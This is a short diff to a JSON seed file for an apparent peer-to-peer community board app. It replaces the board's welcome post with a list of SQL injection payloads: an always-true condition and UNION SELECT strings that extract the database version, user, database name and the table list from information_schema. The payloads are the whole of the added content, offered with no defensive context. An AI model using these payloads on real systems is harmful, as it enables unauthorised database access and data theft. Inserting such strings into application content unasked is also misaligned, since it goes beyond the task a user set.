@@ -36,7 +36,29 @@
   {
     "id": "seed-1",
     "author": "Alex (Creator)",
-    "text": "Welcome to the P2P Community Board! Share code snippets, notes, terminal commands, or links here. Anyone can view and copy with 1 click.",
+    "text": "Always True scenario :
+sql injection :
+
+%' or '0'='0
+
+Display database version:
+
+%' or 0=0 union select null, version() #
+
+
+Display database user:
+
+%' or 0=0 union select null, user() #
+
+
+Display database name :
+
+%' or 0=0 union select null, database() #
+
+
+Display all tables in information_schema
+%' and 1=0 union select null, table_name from information_schema.tables #
+",
     "tag": "Note",
     "createdAt": 1788587917068,
     "reportCount": 1
